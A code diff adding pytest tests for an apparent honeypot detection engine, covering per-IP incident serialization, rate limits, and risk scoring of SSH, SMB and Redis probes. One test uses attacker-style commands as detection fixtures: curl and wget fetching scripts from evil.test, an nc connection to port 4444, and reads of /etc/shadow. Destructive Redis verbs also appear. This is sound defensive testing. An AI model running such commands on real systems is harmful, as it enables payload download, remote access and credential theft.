@@ -1353,4 +1353,351 @@ def test_correlation_window_uses_most_recent_events_not_oldest(
     assert body["incident"]["enforced"] is True
 
 
+def test_concurrent_process_event_serializes_per_ip_without_duplicates_or_downgrade(
+    api_client: TestClient,
+) -> None:
+    from concurrent.futures import ThreadPoolExecutor
+
+    from backend.containment import quarantine_ip
+    from backend.db import get_connection
+    from backend.engine import process_event
+    from backend.models import HoneypotEventIn
+
+    # B1/B5: concurrent events for the same IP must produce exactly 1 open incident
+    events = [
+        HoneypotEventIn(
+            source_ip="10.10.10.55",
+            source_port=51000 + i,
+            target_ip="10.10.10.1",
+            target_port=8088,
+            honeypot_service="http_decoy",
+            event_type="http_sensitive_probe",
+            details={"method": "GET", "path": "/admin"},
+            timestamp=f"2026-12-27T09:00:{i:02d}Z",
+        )
+        for i in range(8)
+    ]
+    with ThreadPoolExecutor(max_workers=8) as pool:
+        results = list(pool.map(process_event, events))
+
+    inc_ids = {r["incident"]["id"] for r in results}
+    assert len(inc_ids) == 1
+
+    conn = get_connection()
+    try:
+        open_count = conn.execute(
+            """
+            SELECT COUNT(*) FROM incidents
+            WHERE source_ip = '10.10.10.55'
+              AND status IN ('pending_approval', 'auto_quarantined', 'quarantined')
+            """
+        ).fetchone()[0]
+        assert open_count == 1
+    finally:
+        conn.close()
+
+    # Actively enforced block must NEVER downgrade to pending_approval on a follow-up low-risk event
+    quarantine_ip("10.10.10.56", reason="pre-enforced test block")
+    low_event = HoneypotEventIn(
+        source_ip="10.10.10.56",
+        source_port=51100,
+        target_ip="10.10.10.1",
+        target_port=8088,
+        honeypot_service="http_decoy",
+        event_type="http_probe",
+        details={"method": "GET", "path": "/"},
+        timestamp="2026-12-27T09:01:00Z",
+    )
+    follow_up = process_event(low_event)
+    assert follow_up["incident"]["status"] == "auto_quarantined"
+    assert follow_up["incident"]["enforced"] is True
+
+
+def test_rate_limit_buckets_by_service_and_event_type(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    from backend import engine as engine_module
+
+    engine_module.reset_ingest_rate_limiter()
+    monkeypatch.setattr(engine_module, "INGEST_RATE_LIMIT_PER_SOURCE", 3)
+
+    # Flood Redis PING probes until capped
+    assert engine_module.check_ingest_rate_limit("10.10.10.10", "redis_decoy", "redis_probe") is True
+    assert engine_module.check_ingest_rate_limit("10.10.10.10", "redis_decoy", "redis_probe") is True
+    assert engine_module.check_ingest_rate_limit("10.10.10.10", "redis_decoy", "redis_probe") is True
+    assert engine_module.check_ingest_rate_limit("10.10.10.10", "redis_decoy", "redis_probe") is False
+
+    # Other services/event types for the same IP MUST remain allowed
+    assert engine_module.check_ingest_rate_limit("10.10.10.10", "ssh_decoy", "ssh_login_attempt") is True
+    assert engine_module.check_ingest_rate_limit("10.10.10.10", "smb_decoy", "smb_probe") is True
+    assert engine_module.check_ingest_rate_limit("10.10.10.10", "http_decoy", "http_sensitive_probe") is True
+    assert engine_module.get_dropped_events_count() == 1
+
+
+def test_window_eviction_preserves_distinct_service_event_types(
+    api_client: TestClient,
+) -> None:
+    from backend.db import get_connection
+    from backend.engine import process_event
+    from backend.models import HoneypotEventIn
+
+    # Attack happens FIRST (SSH login + recon command)
+    process_event(
+        HoneypotEventIn(
+            source_ip="10.10.10.77",
+            source_port=52001,
+            target_ip="10.10.10.1",
+            target_port=2222,
+            honeypot_service="ssh_decoy",
+            event_type="ssh_login_attempt",
+            details={"username": "root", "session_id": "evict-1"},
+            timestamp="2026-12-27T09:00:00Z",
+        )
+    )
+    process_event(
+        HoneypotEventIn(
+            source_ip="10.10.10.77",
+            source_port=52001,
+            target_ip="10.10.10.1",
+            target_port=2222,
+            honeypot_service="ssh_decoy",
+            event_type="ssh_command",
+            details={"username": "root", "command": "cat /etc/passwd", "session_id": "evict-1"},
+            timestamp="2026-12-27T09:00:05Z",
+        )
+    )
+
+    # Followed by 120 newer low-risk Redis PINGs inside the same 5-minute window
+    conn = get_connection()
+    try:
+        with conn:
+            for i in range(120):
+                mm = 1 + (i // 60)
+                ss = i % 60
+                conn.execute(
+                    """
+                    INSERT INTO events (
+                        timestamp, source_ip, source_port, target_ip, target_port,
+                        protocol, honeypot_service, event_type, severity,
+                        details_json, incident_id
+                    )
+                    VALUES (?, '10.10.10.77', ?, '10.10.10.1', 6379, 'tcp',
+                            'redis_decoy', 'redis_probe', 'low',
+                            '{"command":"PING","arg_count":0}', NULL)
+                    """,
+                    (f"2026-12-27T09:{mm:02d}:{ss:02d}Z", 41000 + i),
+                )
+    finally:
+        conn.close()
+
+    last_res = process_event(
+        HoneypotEventIn(
+            source_ip="10.10.10.77",
+            source_port=41999,
+            target_ip="10.10.10.1",
+            target_port=6379,
+            honeypot_service="redis_decoy",
+            event_type="redis_probe",
+            details={"command": "PING", "arg_count": 0},
+            timestamp="2026-12-27T09:03:00Z",
+        )
+    )
+    rule_ids = {r["rule_id"] for r in last_res["risk_breakdown"]}
+    assert "ssh_login_attempt" in rule_ids
+    assert "ssh_post_login_recon" in rule_ids
+    assert last_res["risk_tier"] == "high"
+    assert last_res["incident"]["status"] == "auto_quarantined"
+
+
+def test_smb_share_only_scoring_and_multi_protocol_bonus(
+    api_client: TestClient,
+) -> None:
+    from backend.engine import evaluate_risk, process_event
+    from backend.models import HoneypotEventIn
+
+    # Bare SMB header (no shares) and empty shares list must score 0
+    bare_score, bare_rules = evaluate_risk(
+        [
+            {
+                "honeypot_service": "smb_decoy",
+                "event_type": "smb_probe",
+                "details": {"bytes_received": 64},
+            }
+        ]
+    )
+    assert bare_score == 0
+    assert bare_rules == []
+
+    empty_score, empty_rules = evaluate_risk(
+        [
+            {
+                "honeypot_service": "smb_decoy",
+                "event_type": "smb_probe",
+                "details": {"shares": []},
+            }
+        ]
+    )
+    assert empty_score == 0
+    assert empty_rules == []
+
+    # Bare SMB header + /login must NOT auto-block (no smb_share_probe, no multi-protocol bonus)
+    process_event(
+        HoneypotEventIn(
+            source_ip="10.10.10.81",
+            source_port=53001,
+            target_ip="10.10.10.1",
+            target_port=4450,
+            honeypot_service="smb_decoy",
+            event_type="smb_probe",
+            details={"bytes_received": 64},
+            timestamp="2026-12-27T09:10:00Z",
+        )
+    )
+    bare_combo = process_event(
+        HoneypotEventIn(
+            source_ip="10.10.10.81",
+            source_port=53002,
+            target_ip="10.10.10.1",
+            target_port=8088,
+            honeypot_service="http_decoy",
+            event_type="http_sensitive_probe",
+            details={"method": "GET", "path": "/login"},
+            timestamp="2026-12-27T09:10:05Z",
+        )
+    )
+    assert bare_combo["risk_score"] == 25
+    assert bare_combo["risk_tier"] == "noise"
+    assert bare_combo["incident"]["status"] == "pending_approval"
+    assert bare_combo["incident"]["enforced"] is False
+
+    # Actual share probe ("Billing") + /login MUST reach high (30+25+20=75) and auto-block
+    process_event(
+        HoneypotEventIn(
+            source_ip="10.10.10.82",
+            source_port=53011,
+            target_ip="10.10.10.1",
+            target_port=4450,
+            honeypot_service="smb_decoy",
+            event_type="smb_probe",
+            details={"shares": ["Billing"]},
+            timestamp="2026-12-27T09:10:00Z",
+        )
+    )
+    share_combo = process_event(
+        HoneypotEventIn(
+            source_ip="10.10.10.82",
+            source_port=53012,
+            target_ip="10.10.10.1",
+            target_port=8088,
+            honeypot_service="http_decoy",
+            event_type="http_sensitive_probe",
+            details={"method": "GET", "path": "/login"},
+            timestamp="2026-12-27T09:10:05Z",
+        )
+    )
+    assert share_combo["risk_score"] == 75
+    assert share_combo["risk_tier"] == "high"
+    assert share_combo["incident"]["status"] == "auto_quarantined"
+    assert share_combo["incident"]["enforced"] is True
+
+
+def test_ssh_recon_parsing_splits_separators_and_checks_basename() -> None:
+    from backend.engine import _is_ssh_recon_command, _ssh_command_mitre
+
+    for cmd in (
+        "/usr/bin/wget http://evil.test/payload.sh",
+        "ls; cat /etc/shadow",
+        "cd /tmp && curl http://evil.test/a.sh",
+        "nc 10.10.20.50 4444",
+        "ssh root@10.10.20.50",
+        "id",
+        "ls || id",
+        "echo ok | /usr/bin/curl -s http://evil.test",
+        "FOO=1 /bin/cat /etc/passwd",
+        "/sbin/ip a",
+        "ps aux",
+    ):
+        assert _is_ssh_recon_command(cmd) is True, f"Expected recon match for: {cmd!r}"
+
+    for benign in ("ls -la", "pwd", "exit", "echo hello", "cat README.md", ""):
+        assert _is_ssh_recon_command(benign) is False, f"Unexpected recon match for: {benign!r}"
+
+    assert _ssh_command_mitre(["/usr/bin/wget http://evil.test/p"])[0] == "T1105"
+    assert _ssh_command_mitre(["cd /tmp && curl http://evil.test/p"])[0] == "T1105"
+    assert _ssh_command_mitre(["ls; cat /etc/shadow"])[0] == "T1087"
+    assert _ssh_command_mitre(["id"])[0] == "T1059"
+
+
+def test_redis_destructive_verbs_high_risk_and_no_http_volume_autoblock(
+    api_client: TestClient,
+) -> None:
+    from backend.engine import evaluate_risk, process_event
+    from backend.models import HoneypotEventIn
+
+    for idx, details in enumerate(
+        (
+            {"command": "CONFIG SET", "arg_count": 2},
+            {"command": "CONFIG", "subcommand": "SET", "arg_count": 2},
+            {"command": "SLAVEOF", "arg_count": 2},
+            {"command": "REPLICAOF", "arg_count": 2},
+            {"command": "FLUSHALL", "arg_count": 0},
+            {"command": "FLUSHDB", "arg_count": 0},
+        )
+    ):
+        ip = f"10.10.10.{90 + idx}"
+        res = process_event(
+            HoneypotEventIn(
+                source_ip=ip,
+                source_port=54000 + idx,
+                target_ip="10.10.10.1",
+                target_port=6379,
+                honeypot_service="redis_decoy",
+                event_type="redis_probe",
+                details=details,
+                timestamp=f"2026-12-27T09:20:0{idx}Z",
+            )
+        )
+        assert res["risk_score"] == 70, f"Unexpected score for {details}: {res['risk_score']}"
+        assert res["risk_tier"] == "high"
+        assert res["incident"]["status"] == "auto_quarantined"
+        assert any(
+            r["rule_id"] == "redis_destructive_command" for r in res["risk_breakdown"]
+        )
+
+    # CONFIG GET / INFO remain low-risk
+    for benign_cmd in ("CONFIG GET", "CONFIG", "INFO", "PING"):
+        score, rules = evaluate_risk(
+            [
+                {
+                    "honeypot_service": "redis_decoy",
+                    "event_type": "redis_probe",
+                    "details": {"command": benign_cmd, "arg_count": 0},
+                }
+            ]
+        )
+        assert score == 25
+        assert all(r["rule_id"] != "redis_destructive_command" for r in rules)
+
+    # HTTP volume without sensitive paths must NOT auto-block
+    http_res = None
+    for i in range(10):
+        http_res = process_event(
+            HoneypotEventIn(
+                source_ip="10.10.10.99",
+                source_port=55000 + i,
+                target_ip="10.10.10.1",
+                target_port=8088,
+                honeypot_service="http_decoy",
+                event_type="http_probe",
+                details={"method": "GET", "path": "/"},
+                timestamp=f"2026-12-27T09:25:0{i}Z",
+            )
+        )
+    assert http_res is not None
+    assert http_res["risk_score"] == 20
+    assert http_res["risk_tier"] == "noise"
+    assert http_res["incident"]["status"] == "pending_approval"
+    assert http_res["incident"]["enforced"] is False
+
+
 
